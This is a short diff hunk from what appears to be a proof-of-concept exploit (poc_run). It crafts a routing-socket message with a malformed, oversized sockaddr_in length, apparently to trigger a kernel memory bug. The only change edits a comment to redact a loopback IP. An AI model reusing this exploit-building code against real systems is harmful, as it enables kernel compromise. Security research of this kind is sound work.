@@ -15,7 +15,7 @@ function poc_run() {
   write32(msg + 12, 0x41);     // RTA_DST | RTA_AUTHOR
   write32(msg + 20, 0x1234);   // rtm_seq
 
-  // RTA_DST sockaddr_in at 0x98, sa_len 0x58, 127.0.0.1
+  // RTA_DST sockaddr_in at 0x98, sa_len 0x58, <redacted-ip>
   write8(msg + 0x98, 0x58);
   write8(msg + 0x99, 2);       // AF_INET
   write32(msg + 0x9c, 0x0100007f);
